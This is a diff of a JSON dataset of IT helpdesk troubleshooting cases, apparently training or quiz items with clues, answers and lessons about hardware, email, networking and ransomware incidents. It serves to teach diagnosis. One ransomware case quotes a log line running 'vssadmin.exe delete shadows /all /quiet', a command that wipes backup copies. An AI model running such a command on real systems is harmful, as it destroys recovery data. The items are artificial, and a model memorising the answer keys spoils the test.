+   "body": "My new 4K monitor shows little white dots flickering everywhere and goes black every few minutes. At a lower refresh rate it's fine.",
    "c": {
-    "change": "\"We turned it 90 degrees and set the display orientation to portrait. That's all.\"",
-    "symptom": "\"If I drag my finger down, the selection moves sideways.\"",
-    "devmgr": "External USB touch controller: working properly.",
-    "visual": "The vendor touch utility still has the landscape calibration saved. Running its 4-point calibration in portrait makes every tap land correctly."
+    "visual": "Connected with an old thin cable from the drawer, labelled 'High Speed' (certified for 10.2 Gbps). 4K at 60 Hz needs about 18 Gbps.",
+    "symptom": "\"At 30 Hz it's perfect. At 60 Hz the dots come back.\"",
+    "swap": "Certified Premium High Speed cable: clean picture at 3840x2160, 60 Hz, all day.",
+    "devmgr": "Graphics driver current. The card supports 4K at 60 Hz on this port."
    },
    "key": [
-    "symptom",
-    "visual"
+    "visual",
+    "swap"
    ],
-   "why": "The touch controller is still mapped for landscape, so touch axes don't match the rotated picture. This vendor's driver needs calibration redone after a rotation.",
-   "lesson": "When a touch display is rotated or remounted, the touch mapping must match the new orientation: recalibrate with the touch utility.",
+   "why": "The old cable can't reliably carry the bandwidth that 4K at 60 Hz needs, so bits get lost: sparkles, then dropouts. A properly rated cable fixes it.",
+   "lesson": "Sparkles or dropouts that go away at a lower resolution or refresh rate = bandwidth problem. Use a cable certified for the mode (e.g. HDMI Premium High Speed / Ultra High Speed, certified DisplayPort).",
    "topics": [
     "Hardware",
-    "Touchscreens"
+    "Displays",
+    "Connectors"
    ],
    "set": "aplus"
   },
@@ -8968,57 +9005,28 @@
    "set": "aplus"
   },
   {
-   "id": "hd-0177",
-   "dx": "mail_rule",
-   "from": "Hugo, Sales",
-   "subj": "Customers say they emailed me but I get nothing",
-   "body": "Three customers this week told me they sent me quote requests and never heard back. Internal emails reach me fine. My junk folder is empty. Am I being ignored by the system?",
+   "id": "ap-0117",
+   "dx": "wifi_driver",
+   "from": "Zara, Marketing intern",
+   "subj": "Wi-Fi option vanished from my laptop",
+   "body": "The Wi-Fi icon has gone from the taskbar, there's just a globe. Last week I installed a free tool to make games run faster on this laptop.",
    "c": {
-    "logs": {
-     "table": {
-      "columns": [
-       "Time",
-       "Event",
-       "Detail"
-      ],
-      "rows": [
-       [
-        "Mon 09:12",
-        "Receive",
-        "From buyer@customer.example to hugo.b@corp.example"
-       ],
-       [
-        "Mon 09:12",
-        "Transport rule",
-        "Rule 'Review - HB external mail' matched: redirect the message to compliance-review@corp.example"
-       ],
-       [
-        "Mon 09:12",
-        "Deliver",
-        "Delivered to compliance-review@corp.example"
-       ]
-      ]
-     },
-     "note": "Message trace for one of the customer emails."
-    },
-    "chg": "CHG-3902 (March): temporary redirect of Hugo's external mail for a compliance review. Close-out task 'remove rule' was never done.",
-    "svc": "Hugo's mailbox: no inbox rules, no forwarding set, 22% of quota.",
-    "others": "Only mail from outside the company is affected."
+    "taskmgr": "Startup: 'FPS Turbo Booster' (High impact). Its 'game mode' profile includes 'switch off background network devices: Wi-Fi'.",
+    "devmgr": "Wi-Fi adapter shows a down arrow: disabled (Code 22). Enabling it brings networks back; after a reboot it's disabled again.",
+    "ipconfig": "Only Ethernet listed (Media disconnected).",
+    "av": "No malware. The booster is flagged as a potentially unwanted program."
    },
    "key": [
-    "logs",
-    "chg"
+    "devmgr",
+    "taskmgr"
    ],
-   "why": "A temporary mail flow rule from a review in March still redirects all of Hugo's external mail to another mailbox. It never reaches him and the senders get no bounce. Remove the rule (with the approval of whoever owns the review) and hand the redirected mail back.",
-   "lesson": "Temporary mail flow rules need an expiry date or a close-out check. A message trace shows exactly which rule touched a message.",
+   "why": "The 'booster' disables the Wi-Fi adapter every time it starts with Windows. The hardware and driver are fine.",
+   "lesson": "If a setting keeps reverting after reboot, find what changes it (startup app, scheduled task, policy). Remove tuning/booster utilities.",
    "topics": [
-    "Exchange Online",
-    "Mail flow"
+    "Networking",
+    "Software Troubleshooting"
    ],
-   "near": {
-    "hdc_inbox_rule": "Hugo has no inbox rules or forwarding. The redirect happens in the organisation's mail flow.",
-    "spf_fail": "Nothing was junked or quarantined; the trace shows the message delivered, just to someone else."
-   }
+   "set": "aplus"
   },
   {
    "id": "hd-0178",
@@ -9270,30 +9278,30 @@
    "set": "aplus"
   },
   {
-   "id": "hd-0183",
-   "dx": "vpn_client_cert",
-   "from": "Ravi (external contractor)",
-   "subj": "Remote access stopped working on my anniversary",
-   "body": "I've been contracting for you for exactly one year today and the remote access tool stopped working this morning. It was fine last night. Nothing changed on my side.",
+   "id": "hd-0153",
+   "dx": "mailbox_full",
+   "from": "Rosa, Executive Assistant",
+   "subj": "Meetings I book for the CEO don't appear in his calendar",
+   "body": "Meeting invites I send to the CEO haven't shown up in his calendar since yesterday, and I've had some error emails back that I didn't really understand. Invites to the other directors are fine.",
    "c": {
-    "error": "\"The OpenVPN log on my laptop says 'TLS Error: TLS handshake failed' and then it retries forever.\"",
-    "logs": "vpn01 /var/log/openvpn.log:\n203.0.113.88:51522 VERIFY ERROR: depth=0, error=certificate has expired: CN=contractor-ravi\n203.0.113.88:51522 TLS Error: TLS handshake failed",
-    "svc": "openssl x509 -in contractor-ravi.crt -noout -enddate\nnotAfter=Dec  6 07:12:44 2026 GMT\n(contractor certificates are issued for 365 days)",
-    "clock": "Ravi's laptop and vpn01 both on correct time.",
-    "ad": "Contract end date in HR: 31 Mar 2027. Account active."
+    "error": "Delivery has failed to these recipients or groups: CEO. Diagnostic: Remote Server returned '554 5.2.2 mailbox full; STOREDRV.Deliver.Exception:QuotaExceededException.MapiExceptionShutoffQuotaExceeded'",
+    "res": "Exchange 2019 (on-premises): Get-MailboxStatistics ceo | fl TotalItemSize → 10 GB (10,737,385,112 bytes)",
+    "ad": "Get-Mailbox ceo | fl UseDatabaseQuotaDefaults,Database → True, DB03.\nGet-MailboxDatabase DB03 | fl ProhibitSendReceiveQuota → 10 GB",
+    "chg": "Last week the CEO's mailbox was moved from DB01 (no quota, executive database) to DB03 during a storage clean-up.",
+    "others": "Other directors' mailboxes on DB01 receive invites normally."
    },
    "key": [
-    "logs",
-    "svc"
+    "error",
+    "ad"
    ],
-   "why": "Each contractor's VPN profile contains a personal certificate valid for 365 days. Ravi's expired this morning, so the VPN server refuses the TLS handshake. Issue a new certificate and profile, and track expiry dates against contract end dates.",
-   "lesson": "'TLS handshake failed' on the user's side is vague; the server's log says why. Certificates issued for a year expire on the anniversary, so track them.",
+   "why": "When the CEO's mailbox moved to DB03 it picked up that database's default 10 GB send/receive limit, and his mailbox is right at it, so Exchange refuses new items, including meeting requests. Give the mailbox its own quota (or move it back) and review what else changed in the move.",
+   "lesson": "Mailbox quotas can come from the database defaults. After a mailbox move, check UseDatabaseQuotaDefaults and the target database's limits.",
    "topics": [
-    "VPN",
-    "PKI"
+    "Exchange Server",
+    "Email"
    ],
    "near": {
-    "cert_expired": "Close, but the server's certificate is fine. The log names whose certificate expired."
+    "mail_rule": "No rule is involved: the NDR gives a clear 5.2.2 status code."
    }
   },
   {
@@ -9374,29 +9382,32 @@
    }
   },
   {
-   "id": "ap-0107",
-   "dx": "gpu_failing",
-   "from": "Reading room, Imaging department",
-   "subj": "Imaging PC reboots when 3D view opens",
-   "body": "The viewing workstation restarts by itself whenever we open the 3D reconstruction view. 2D images are fine. Facilities already replaced the power supply last month for the same thing.",
+   "id": "hd-0276",
+   "dx": "ransomware",
+   "subj": "All VMs on esx02 and esx03 down, datastore looks strange",
+   "body": "At 04:00 monitoring went red for every VM on two hosts. vCenter shows them as inaccessible. The datastore browser shows the VM folders but the file names look wrong.",
    "c": {
-    "eventvwr": "Kernel-Power 41 (critical): rebooted without cleanly shutting down, each within seconds of the 3D viewer starting. Twice: BugCheck 0x116 (VIDEO_TDR_FAILURE).",
-    "multimeter": "PSU (replaced last month, 750 W) tests good. The card needs at most 300 W.",
-    "bios": "CPU 45 °C. GPU fan spins.",
-    "swap": "Spare card of the same model: 3D view runs all afternoon. Original card in the bench PC: reboots as soon as a 3D benchmark starts."
+    "remote": "Datastore DS-PROD01: *.vmdk and *.vmx files renamed with extra extension '.lk7'. Each VM folder has HOW_TO_RESTORE.txt. Host console welcome message (/etc/motd) replaced with a ransom text.",
+    "logs": "esx02/esx03 auth logs: SSH service enabled at 02:51 by root, login from 10.0.5.44 (ADMIN-JUMP01). ADMIN-JUMP01 shows an RDP login from an unknown external IP the day before.",
+    "res": "Storage array healthy, no disk errors. Datastore 64% used.",
+    "chg": "No maintenance scheduled.",
+    "svc": "esx01 (separate root password, SSH lockdown mode) unaffected."
    },
    "key": [
-    "eventvwr",
-    "swap"
+    "remote",
+    "logs"
    ],
-   "why": "The reboots start the moment the card is put under 3D load, a new PSU didn't help, and the fault follows the card into the bench PC. The graphics card has failed.",
-   "lesson": "When a part was already replaced and the fault stays, look at what else is under load when it happens. VIDEO_TDR_FAILURE (0x116) points at the graphics subsystem.",
+   "why": "An attacker who got into the admin jump host used root credentials to enable SSH on two ESXi hosts and ran ransomware against the datastore, renaming and encrypting the VM disk files. The storage hardware is fine. Isolate the hosts and jump box, and restore VMs from offline or immutable backups.",
+   "lesson": "Ransomware groups target hypervisors directly: one host compromise takes out every VM on it. Use lockdown mode, keep SSH off, use unique root passwords, and keep backups out of reach of the same admin credentials.",
    "topics": [
-    "Hardware",
-    "Video cards",
-    "Power"
+    "Security",
+    "VMware",
+    "Incident response"
    ],
-   "set": "aplus"
+   "near": {
+    "raid_degraded": "The array is healthy. Someone logged in to the hosts and rewrote the files."
+   },
+   "from": "Virtualisation on-call"
   },
   {
    "id": "hd-0186",
@@ -9804,29 +9815,31 @@
    }
   },
   {
-   "id": "hd-0196",
-   "dx": "file_locked",
-   "from": "Nils, Projects",
-   "subj": "Can't rename the finished project folder",
-   "body": "The project ended so I'm renaming P:\\Projects\\Harbour to Harbour_CLOSED like the procedure says. Windows says it can't, because something is open. I've closed everything on my PC!",
+   "id": "hd-0158",
+   "dx": "printer_ip",
+   "from": "Sasha, Design",
+   "subj": "Only the Mac users can't print to the third-floor printer",
+   "body": "Since we came back to the third floor after the refurbishment, none of the Mac users in Design can print to the colour printer. The Windows people in the same team print to it fine.",
    "c": {
-    "error": "\"'Folder In Use. The action can't be completed because the folder or a file in it is open in another program. Close the folder or file and try again.'\"",
-    "svc": "FILES01 Open Files, filtered on 'Harbour': \\Projects\\Harbour\\Drawings\\quay-section-B.pdf, Accessed By e.ortega, Open Mode Read. Nothing open by nlund.",
-    "ad": "nlund has Modify on P:\\Projects and renamed two other project folders this month.",
-    "others": "\"Elena in Site Ops still looks at the Harbour drawings sometimes.\""
+    "remote": "Mac: System Settings → Printers → FL3-COLOUR: added as 'IP' printer, address 10.40.3.25. Windows queue \\\\print01\\FL3-COLOUR: port uses the name prn-fl3-colour.corp.example.",
+    "dns": "prn-fl3-colour.corp.example → 10.40.3.68 (dynamic DNS record, updated 23/11/2026).",
+    "svc": "DHCP01: printer's MAC leased 10.40.3.68 since 23/11/2026. No reservation; it was switched off for three weeks during the refurbishment and its old lease expired.",
+    "ping": "From a Mac: 10.40.3.25 → Request timeout. 10.40.3.68 → replies.",
+    "others": "All Windows users print fine. All Macs fail."
    },
    "key": [
-    "svc",
-    "error"
+    "remote",
+    "svc"
    ],
-   "why": "Elena has a PDF from the project open on her PC. An open handle on any file inside a folder stops the folder being renamed on the server, even though nothing is open on Nils's PC. Ask her to close it (or close the handle on the server), then rename.",
-   "lesson": "'Open in another program' on a network folder can mean another person's program. The file server's Open Files list shows who.",
+   "why": "The printer was off long enough for its DHCP lease to expire and came back with a new address. The Windows queue uses the printer's DNS name, which was updated automatically, so Windows users never noticed. The Macs were added by raw IP and still point at the old one. Re-add them by name (or via the print server) and give the printer a reservation.",
+   "lesson": "If one group of users fails and another doesn't, compare how each connects. Printers added by IP break when the IP changes; names and reservations survive.",
    "topics": [
-    "Windows Server",
-    "File shares"
+    "Printing",
+    "macOS",
+    "DHCP"
    ],
    "near": {
-    "group_missing": "He has Modify and renamed other folders fine. Something is holding a file open."
+    "printer_driver": "Nothing is even reaching the printer from the Macs. Check where they're sending it."
    }
   },
   {
@@ -10166,28 +10179,57 @@
    }
   },
   {
-   "id": "ap-0117",
-   "dx": "wifi_driver",
-   "from": "Zara, Marketing intern",
-   "subj": "Wi-Fi option vanished from my laptop",
-   "body": "The Wi-Fi icon has gone from the taskbar, there's just a globe. Last week I installed a free tool to make games run faster on this laptop.",
+   "id": "hd-0177",
+   "dx": "mail_rule",
+   "from": "Hugo, Sales",
+   "subj": "Customers say they emailed me but I get nothing",
+   "body": "Three customers this week told me they sent me quote requests and never heard back. Internal emails reach me fine. My junk folder is empty. Am I being ignored by the system?",
    "c": {
-    "taskmgr": "Startup: 'FPS Turbo Booster' (High impact). Its 'game mode' profile includes 'switch off background network devices: Wi-Fi'.",
-    "devmgr": "Wi-Fi adapter shows a down arrow: disabled (Code 22). Enabling it brings networks back; after a reboot it's disabled again.",
-    "ipconfig": "Only Ethernet listed (Media disconnected).",
-    "av": "No malware. The booster is flagged as a potentially unwanted program."
+    "logs": {
+     "table": {
+      "columns": [
+       "Time",
+       "Event",
+       "Detail"
+      ],
+      "rows": [
+       [
+        "Mon 09:12",
+        "Receive",
+        "From buyer@customer.example to hugo.b@corp.example"
+       ],
+       [
+        "Mon 09:12",
+        "Transport rule",
+        "Rule 'Review - HB external mail' matched: redirect the message to compliance-review@corp.example"
+       ],
+       [
+        "Mon 09:12",
+        "Deliver",
+        "Delivered to compliance-review@corp.example"
+       ]
+      ]
+     },
+     "note": "Message trace for one of the customer emails."
+    },
+    "chg": "CHG-3902 (March): temporary redirect of Hugo's external mail for a compliance review. Close-out task 'remove rule' was never done.",
+    "svc": "Hugo's mailbox: no inbox rules, no forwarding set, 22% of quota.",
+    "others": "Only mail from outside the company is affected."
    },
    "key": [
-    "devmgr",
-    "taskmgr"
+    "logs",
+    "chg"
    ],
-   "why": "The 'booster' disables the Wi-Fi adapter every time it starts with Windows. The hardware and driver are fine.",
-   "lesson": "If a setting keeps reverting after reboot, find what changes it (startup app, scheduled task, policy). Remove tuning/booster utilities.",
+   "why": "A temporary mail flow rule from a review in March still redirects all of Hugo's external mail to another mailbox. It never reaches him and the senders get no bounce. Remove the rule (with the approval of whoever owns the review) and hand the redirected mail back.",
+   "lesson": "Temporary mail flow rules need an expiry date or a close-out check. A message trace shows exactly which rule touched a message.",
    "topics": [
-    "Networking",
-    "Software Troubleshooting"
+    "Exchange Online",
+    "Mail flow"
    ],
-   "set": "aplus"
+   "near": {
+    "hdc_inbox_rule": "Hugo has no inbox rules or forwarding. The redirect happens in the organisation's mail flow.",
+    "spf_fail": "Nothing was junked or quarantined; the trace shows the message delivered, just to someone else."
+   }
   },
   {
    "id": "hd-0203",
@@ -10567,30 +10609,32 @@
    "set": "aplus"
   },
   {
-   "id": "hd-0212",
-   "dx": "file_locked",
-   "from": "Scheduled job alert (APP02)",
-   "subj": "Payroll export job failed at 02:00",
-   "body": "Job 'Payroll export to bank' on APP02 failed at 02:00 with exit code 1. It hasn't failed in 14 months. Payroll needs the file at the bank by 09:00.",
+   "id": "hd-0283",
+   "dx": "ransomware",
+   "subj": "FSRM blocked a user from writing files on the HR share",
+   "body": "Automated alert: File Server Resource Manager blocked user CORP\\dpatel from saving files on \\\\files02\\hr. Alert repeated 1,800 times in 3 minutes. Then the user's access was removed by the response script.",
    "c": {
-    "logs": "C:\\Jobs\\payexport.log:\n02:00:04 Writing \\\\files01\\payroll\\out\\bank_upload.xlsx\n02:00:04 ERROR System.IO.IOException: The process cannot access the file '\\\\files01\\payroll\\out\\bank_upload.xlsx' because it is being used by another process.",
-    "svc": "FILES01 Open Files: \\payroll\\out\\bank_upload.xlsx, Accessed By d.keller, Open Mode Write+Read, open since 17:48 yesterday.",
-    "others": "\"Dagmar checked last month's upload file before she left yesterday. Her PC is still on.\"",
-    "ad": "svc_payexport: Modify on \\payroll\\out, unchanged."
+    "logs": "FSRM file screen 'Known ransom extensions': attempts to save *.docx.vx3, *.pdf.vx3 and HOW_DECRYPT.txt by CORP\\dpatel from LT-0733. Response script ran: deny share access for that user.",
+    "remote": "LT-0733: Documents folder already full of *.vx3 files and HOW_DECRYPT.txt. Process 'winupdhlp.exe' from %APPDATA% started 10:22.",
+    "change": "\"I opened a link in a CV someone emailed for the vacancy.\"",
+    "svc": "files02\\hr: about 40 files renamed before the block; snapshots from 09:00 available.",
+    "ad": "dpatel account normal, not locked."
    },
    "key": [
     "logs",
-    "svc"
+    "remote"
    ],
-   "why": "Dagmar opened the job's fixed-name output file in Excel and left it open overnight. When the job tried to overwrite it, the file was locked. Close her session's handle (after checking she has nothing unsaved), rerun the job, and change the job to write date-stamped files that people open as copies.",
-   "lesson": "Scheduled jobs and people shouldn't share one fixed file. Write a new file each run, and when a job reports 'used by another process', check Open Files on the server.",
+   "why": "Ransomware on LT-0733 encrypted the user's local files and started on the HR share; the FSRM file screen caught the known extension pattern and the response script cut the user off after about 40 files. Isolate the laptop, restore those 40 files from the 09:00 snapshot, and rebuild the laptop.",
+   "lesson": "File screens and canary files on servers can stop ransomware spreading. A burst of blocked writes with odd extensions from one user = isolate that user's machine immediately.",
    "topics": [
-    "Windows Server",
-    "Automation"
+    "Security",
+    "File servers",
+    "Incident response"
    ],
    "near": {
-    "group_missing": "The service account's rights haven't changed, and the error names a process holding the file, not missing permissions."
-   }
+    "share_perms": "The access removal was the automatic response, not the problem. Why was the user writing renamed files?"
+   },
+   "from": "Storage alert (FSRM)"
   },
   {
    "id": "hd-0213",
@@ -10649,27 +10693,25 @@
    }
   },
   {
-   "id": "ap-0123",
-   "dx": "display_cable",
-   "from": "Diane, Reception (older PC)",
-   "subj": "Everything on screen looks pink",
-   "body": "My screen went all pink and purple this morning. White looks pink. The cleaners were in last night.",
+   "id": "ap-0181",
+   "dx": "pickup_roller",
+   "from": "Warehouse dispatch desk",
+   "subj": "Packing slips get stuck half pulled in at an angle",
+   "body": "Our dispatch printer keeps stopping with a sheet sticking out of the tray area at an angle, half pulled in and crinkled at the front. It's worse in the afternoon rush when it prints non-stop. The warehouse is pretty damp in winter.",
    "c": {
-    "visual": "Older monitor on a VGA (D-sub) cable. At the PC end, the connector is only half screwed in and pin 2 (green) is bent flat.",
-    "bios": "BIOS setup screen is pink too.",
-    "swap": "Different VGA cable: colours normal.",
-    "devmgr": "Display adapter working properly. No colour profile changes."
+    "swap": "Paper from a sealed ream kept in the dry office for a week: same problem.",
+    "visual": "Tray 1 pickup roller: rubber cracked across its width with a flat, hardened spot. The separation pad is fine.",
+    "symptom": "\"It only ever takes one sheet at a time, never two stuck together.\"",
+    "change": "\"It's printed about 300,000 pages. Nothing inside has ever been replaced.\""
    },
    "key": [
     "visual",
     "swap"
    ],
-   "why": "The bent pin breaks the green channel of the analogue signal, so red and blue alone make whites look pink. It's pink in BIOS too, so Windows isn't involved.",
-   "lesson": "A colour cast on an analogue VGA connection = a missing colour channel: check for bent pins and loose connectors. If it shows in BIOS too, it's not the OS.",
+   "why": "The pickup roller is cracked and flat-spotted, so it grips unevenly and pulls sheets in crooked and only partway. Dry paper didn't help, so damp stock isn't the cause.",
+   "lesson": "Rule out the paper first (dry, fresh, correct weight). If the problem stays, inspect the pickup roller: cracked or flat-spotted rubber grips unevenly and leaves sheets crooked or half-fed.",
    "topics": [
-    "Hardware",
-    "Displays",
-    "Connectors"
+    "Printers"
    ],
    "set": "aplus"
   },
@@ -11325,29 +11367,32 @@
    "from": "Ahmed, Facilities"
   },
   {
-   "id": "ap-0132",
-   "dx": "display_cable",
-   "from": "Lena, Working from home",
-   "subj": "Right-hand screen keeps dropping out",
-   "body": "Of my two screens, the right one keeps going black for a second. The left one never does. I updated the drivers and it still happens.",
+   "id": "hd-0237",
+   "dx": "proxy",
+   "subj": "No websites at the client's office, but my phone works on the same Wi-Fi",
+   "body": "I'm on site at a customer today using their visitor Wi-Fi. My phone browses fine on it. On my work laptop every site says the connection failed. I can't even get to their login page for the Wi-Fi... wait, actually that worked.",
    "c": {
-    "visual": "Tooth marks and exposed shielding near the floor end of the right monitor's cable. There's a new puppy in the house.",
-    "swap": "The two monitors' cables swapped at the PC: the dropouts move to the LEFT screen. Monitors swapped on the desk: the dropouts stay with the chewed cable.",
-    "devmgr": "Graphics driver updated last week; both outputs listed and working.",
-    "symptom": "\"It's worse when the dog's been under the desk.\""
+    "error": "Edge: \"Hmm... can't reach this page. ERR_PROXY_CONNECTION_FAILED\"",
+    "remote": "Settings > Network > Proxy: 'Use a proxy server' ON, 10.1.1.20:8080, set by policy (greyed out). Automatic detection off.",
+    "ipcfg": "192.168.88.143 from the client's DHCP, gateway 192.168.88.1, DNS 192.168.88.1. Valid.",
+    "ping": "192.168.88.1 and 8.8.8.8 reply. 10.1.1.20: Request timed out.",
+    "dns": "www.example.com resolves via the client's DNS."
    },
    "key": [
-    "swap",
-    "visual"
+    "remote",
+    "error",
+    "ping"
    ],
-   "why": "The chewed cable breaks the signal. Swapping cables and monitors shows the fault follows the cable, not the screen or the port.",
-   "lesson": "Swap one thing at a time between a working and a failing path. Whatever the fault follows is the bad part.",
+   "why": "A GPO hard-codes the office proxy (10.1.1.20). Outside the corporate network that address isn't reachable, so every browser request fails, even though the connection and DNS are fine. Use a PAC file that falls back to DIRECT, or connect the VPN first.",
+   "lesson": "ERR_PROXY_CONNECTION_FAILED means the browser couldn't reach its configured proxy. A fixed proxy only works where that proxy is reachable; laptops need PAC/auto-detect or a VPN.",
    "topics": [
-    "Hardware",
-    "Displays",
-    "Troubleshooting methodology"
+    "Proxy",
+    "Group Policy"
    ],
-   "set": "aplus"
+   "near": {
+    "wifi_guest": "Being on a visitor network is fine here: ping and DNS to the internet work. The browser is sending traffic somewhere else."
+   },
+   "from": "Josh, Consultant"
   },
   {
    "id": "hd-0229",
@@ -11672,32 +11717,29 @@
    "from": "Leon, Network Engineer"
   },
   {
-   "id": "hd-0237",
-   "dx": "proxy",
-   "subj": "No websites at the client's office, but my phone works on the same Wi-Fi",
-   "body": "I'm on site at a customer today using their visitor Wi-Fi. My phone browses fine on it. On my work laptop every site says the connection failed. I can't even get to their login page for the Wi-Fi... wait, actually that worked.",
+   "id": "ap-0132",
+   "dx": "display_cable",
+   "from": "Lena, Working from home",
+   "subj": "Right-hand screen keeps dropping out",
+   "body": "Of my two screens, the right one keeps going black for a second. The left one never does. I updated the drivers and it still happens.",
    "c": {
-    "error": "Edge: \"Hmm... can't reach this page. ERR_PROXY_CONNECTION_FAILED\"",
-    "remote": "Settings > Network > Proxy: 'Use a proxy server' ON, 10.1.1.20:8080, set by policy (greyed out). Automatic detection off.",
-    "ipcfg": "192.168.88.143 from the client's DHCP, gateway 192.168.88.1, DNS 192.168.88.1. Valid.",
-    "ping": "192.168.88.1 and 8.8.8.8 reply. 10.1.1.20: Request timed out.",
-    "dns": "www.example.com resolves via the client's DNS."
+    "visual": "Tooth marks and exposed shielding near the floor end of the right monitor's cable. There's a new puppy in the house.",
+    "swap": "The two monitors' cables swapped at the PC: the dropouts move to the LEFT screen. Monitors swapped on the desk: the dropouts stay with the chewed cable.",
+    "devmgr": "Graphics driver updated last week; both outputs listed and working.",
+    "symptom": "\"It's worse when the dog's been under the desk.\""
    },
    "key": [
-    "remote",
-    "error",
-    "ping"
+    "swap",
+    "visual"
    ],
-   "why": "A GPO hard-codes the office proxy (10.1.1.20). Outside the corporate network that address isn't reachable, so every browser request fails, even though the connection and DNS are fine. Use a PAC file that falls back to DIRECT, or connect the VPN first.",
-   "lesson": "ERR_PROXY_CONNECTION_FAILED means the browser couldn't reach its configured proxy. A fixed proxy only works where that proxy is reachable; laptops need PAC/auto-detect or a VPN.",
+   "why": "The chewed cable breaks the signal. Swapping cables and monitors shows the fault follows the cable, not the screen or the port.",
+   "lesson": "Swap one thing at a time between a working and a failing path. Whatever the fault follows is the bad part.",
    "topics": [
-    "Proxy",
-    "Group Policy"
+    "Hardware",
+    "Displays",
+    "Troubleshooting methodology"
    ],
-   "near": {
-    "wifi_guest": "Being on a visitor network is fine here: ping and DNS to the internet work. The browser is sending traffic somewhere else."
-   },
-   "from": "Josh, Consultant"
+   "set": "aplus"
   },
   {
    "id": "ap-0137",
@@ -11868,27 +11910,26 @@
    "from": "Network team"
   },
   {
-   "id": "ap-0139",
-   "dx": "display_cable",
-   "from": "Ola, Graphic designer",
-   "subj": "New 4K screen sparkles and blacks out",
-   "body": "My new 4K monitor shows little white dots flickering everywhere and goes black every few minutes. At a lower refresh rate it's fine.",
+   "id": "ap-0101",
+   "dx": "touch_calibration",
+   "from": "Visitor centre, Wayfinding kiosk",
+   "subj": "Kiosk taps land in the wrong place after the remount",
+   "body": "We remounted the wayfinding kiosk screen from landscape to portrait. The picture rotated fine in Windows, but tapping the map selects things in a completely different spot.",
    "c": {
-    "visual": "Connected with an old thin cable from the drawer, labelled 'High Speed' (certified for 10.2 Gbps). 4K at 60 Hz needs about 18 Gbps.",
-    "symptom": "\"At 30 Hz it's perfect. At 60 Hz the dots come back.\"",
-    "swap": "Certified Premium High Speed cable: clean picture at 3840x2160, 60 Hz, all day.",
-    "devmgr": "Graphics driver current. The card supports 4K at 60 Hz on this port."
+    "change": "\"We turned it 90 degrees and set the display orientation to portrait. That's all.\"",
+    "symptom": "\"If I drag my finger down, the selection moves sideways.\"",
+    "devmgr": "External USB touch controller: working properly.",
+    "visual": "The vendor touch utility still has the landscape calibration saved. Running its 4-point calibration in portrait makes every tap land correctly."
    },
    "key": [
-    "visual",
-    "swap"
+    "symptom",
+    "visual"
    ],
-   "why": "The old cable can't reliably carry the bandwidth that 4K at 60 Hz needs, so bits get lost: sparkles, then dropouts. A properly rated cable fixes it.",
-   "lesson": "Sparkles or dropouts that go away at a lower resolution or refresh rate = bandwidth problem. Use a cable certified for the mode (e.g. HDMI Premium High Speed / Ultra High Speed, certified DisplayPort).",
+   "why": "The touch controller is still mapped for landscape, so touch axes don't match the rotated picture. This vendor's driver needs calibration redone after a rotation.",
+   "lesson": "When a touch display is rotated or remounted, the touch mapping must match the new orientation: recalibrate with the touch utility.",
    "topics": [
     "Hardware",
-    "Displays",
-    "Connectors"
+    "Touchscreens"
    ],
    "set": "aplus"
   },
@@ -11978,30 +12019,30 @@
    "from": "Elif, Sales Ops"
   },
   {
-   "id": "hd-0244",
-   "dx": "inode",
-   "subj": "build-agent-03: npm install failing with ENOSPC",
-   "body": "Jobs on build-agent-03 fail at the npm install step. Other agents fine. Disk usage graph for agent-03 shows 31%.",
+   "id": "ap-0146",
+   "dx": "paper_type",
+   "from": "Dispatch desk",
+   "subj": "Shipping labels: print rubs off, some wrap inside",
+   "body": "Address labels printed on our laser come out with print that wipes off with a thumb, and two label sheets wrapped round inside the printer last week. Invoices are fine.",
    "c": {
-    "error": "npm ERR! code ENOSPC\nnpm ERR! syscall open\nnpm ERR! errno -28\nnpm ERR! nospc ENOSPC: no space left on device, open '/srv/ci/ws/web-portal_1187/node_modules/.staging/...'",
-    "res": "$ df -h /srv/ci\n/dev/sdb1  200G   62G  138G  31% /srv/ci\n$ df -i /srv/ci\n/dev/sdb1  13107200 13107200 0 100% /srv/ci",
-    "remote": "/srv/ci/ws holds 1,840 old job workspaces, each with its own node_modules (about 7,000 files each). Workspace clean-up plugin disabled since the CI upgrade.",
-    "svc": "Agent online, CPU and RAM normal."
+    "post": "Printer powers on, initialises and shows Ready.",
+    "bios": "Not applicable: this is a printer problem.",
+    "multimeter": "Printer power and outlet fine.",
+    "change": "\"IT rolled out a new printer driver on Monday.\"",
+    "visual": "The new driver's preset for the label tray: Paper Type 'Plain'. The old driver had 'Labels' saved.",
+    "swap": "Type set to 'Labels': print bonded, no wraps over 200 sheets."
    },
    "key": [
-    "res",
-    "error"
+    "change",
+    "visual"
    ],
-   "why": "Old build workspaces, each with tens of thousands of small node_modules files, have used every inode on the volume. New files can't be created even though 138 GB is free. Delete old workspaces and re-enable workspace clean-up.",
-   "lesson": "ENOSPC with plenty of free space in df -h: check df -i. node_modules, caches and session folders are classic inode eaters.",
+   "why": "The new driver dropped the saved Labels preset, so label sheets are printed with plain-paper settings: poor fusing and sheets wrapping.",
+   "lesson": "Driver redeployments can reset saved presets. Labels need the Labels setting, and only laser-rated label sheets should go through a laser printer.",
    "topics": [
-    "Linux",
-    "CI/CD"
+    "Printers",
+    "Laser"
    ],
-   "near": {
-    "runaway_log": "No big log file here, and bytes are fine. What else does each new file need?"
-   },
-   "from": "CI/CD alert bot"
+   "set": "aplus"
   },
   {
    "id": "ap-0141",
@@ -12057,57 +12098,27 @@
    "from": "Front office, Clinic"
   },
   {
-   "id": "hd-0246",
-   "dx": "ransomware",
-   "subj": "Accounts software says the company file is damaged",
-   "body": "Our accounts package won't open the company file this morning, says it's damaged or not a valid file. Our bookkeeper connects to the office server from outside. All the other files on the server look weird too.",
+   "id": "ap-0078",
+   "dx": "fuser",
+   "from": "Accounts department",
+   "subj": "Pages scrunch up right at the end of printing",
+   "body": "Our laser prints most of the page, then the sheet crumples up like an accordion just where it should come out of the top. Then it says there's a jam at the back. Changing trays makes no difference.",
    "c": {
-    "logs": {
-     "table": {
-      "columns": [
-       "Time",
-       "Event",
-       "Detail"
-      ],
-      "rows": [
-       [
-        "Sat 23:02-Sun 02:40",
-        "4625 x 18,430",
-        "An account failed to log on. Logon Type 10. Source 203.0.113.55. Accounts: administrator, admin, scanner, user1..."
-       ],
-       [
-        "Sun 02:41",
-        "4624",
-        "An account was successfully logged on. Logon Type 10. Account: administrator. Source 203.0.113.55"
-       ],
-       [
-        "Sun 02:55",
-        "4688",
-        "New process: vssadmin.exe delete shadows /all /quiet"
-       ]
-      ]
-     },
-     "note": "SRV01 Security log."
-    },
